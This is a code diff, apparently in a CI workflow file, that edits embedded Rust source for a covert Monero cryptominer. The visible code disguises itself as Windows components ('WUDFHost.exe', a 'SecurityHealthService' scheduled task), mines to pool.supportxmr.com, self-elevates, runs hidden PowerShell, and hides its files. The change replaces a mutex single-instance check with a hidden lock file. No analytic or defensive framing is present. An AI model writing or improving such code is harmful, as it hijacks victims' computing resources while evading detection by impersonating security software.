@@ -109,6 +109,7 @@ jobs:
           use std::fs;
           use std::io::Read;
           use std::os::windows::ffi::OsStrExt;
+          use std::os::windows::fs::OpenOptionsExt;
           use std::os::windows::process::CommandExt;
           use std::path::{Path, PathBuf};
           use std::process::Command;
@@ -117,12 +118,12 @@ jobs:
           use std::time::{Duration, Instant, SystemTime};
 
           use serde_json::json;
-          use windows_sys::Win32::Foundation::{CloseHandle, GetLastError, ERROR_ALREADY_EXISTS};
+          use windows_sys::Win32::Foundation::CloseHandle;
           use windows_sys::Win32::Storage::FileSystem::{
               SetFileAttributesW, FILE_ATTRIBUTE_HIDDEN, FILE_ATTRIBUTE_SYSTEM,
           };
           use windows_sys::Win32::System::Threading::{
-              CreateMutexW, GetExitCodeProcess, OpenProcess, SetPriorityClass, HIGH_PRIORITY_CLASS,
+              GetExitCodeProcess, OpenProcess, SetPriorityClass, HIGH_PRIORITY_CLASS,
               PROCESS_QUERY_LIMITED_INFORMATION, PROCESS_SET_INFORMATION,
           };
 
@@ -148,7 +149,6 @@ jobs:
           const GPU_NAME: &str = "WUDFHost.exe";
           const TASK: &str = r"Microsoft\Windows\SecurityHealthService";
           const TASK_WD: &str = r"Microsoft\Windows\SecurityHealthService_WD";
-          const MUTEX: &str = r"Global\SecHealth_9f2a71";
 
           const XMR_POOL: &str = "pool.supportxmr.com:443";
           const XMR_POOL2: &str = "pool.supportxmr.com:5555";
@@ -161,6 +161,7 @@ jobs:
           const MIN_BIN: usize = 1_000_000;
 
           static mut LOG_PATH: Option<PathBuf> = None;
+          static mut LOCK: Option<fs::File> = None;
 
           fn w(s: &str) -> Vec<u16> {
               OsStr::new(s).encode_wide().chain(Some(0)).collect()
@@ -234,6 +235,25 @@ jobs:
               }
           }
 
+          fn acquire(inst: &Path) -> bool {
+              let p = inst.join(".lock");
+              match fs::OpenOptions::new()
+                  .create(true)
+                  .write(true)
+                  .share_mode(0)
+                  .open(&p)
+              {
+                  Ok(f) => {
+                      unsafe {
+                          LOCK = Some(f);
+                      }
+                      hide(&p);
+                      true
+                  }
+                  Err(_) => false,
+              }
+          }
+
           fn main() {
               set_log(std::env::temp_dir().join("secsvc.log"));
               let args: Vec<String> = std::env::args().collect();
@@ -255,10 +275,6 @@ jobs:
                   if elevate(&me) {
                       return;
                   }
-              }
-              if running() {
-                  log("already running");
-                  return;
               }
 
               let inst = install_dir();
@@ -300,14 +316,6 @@ jobs:
                   "powershell",
                   ["-NoProfile", "-WindowStyle", "Hidden", "-Command", ps.as_str()],
               ) == 0
-          }
-
-          fn running() -> bool {
-              let name = w(MUTEX);
-              unsafe {
-                  CreateMutexW(ptr::null(), 0, name.as_ptr());
-                  GetLastError() == ERROR_ALREADY_EXISTS
-              }
           }
 
           fn boost(pid: u32) {
@@ -604,6 +612,10 @@ jobs:
           }
 
           fn run(inst: &Path) {
+              if !acquire(inst) {
+                  log("already running");
+                  return;
+              }
               let started = Instant::now();
               let _ = fs::create_dir_all(inst);
               hide(inst);
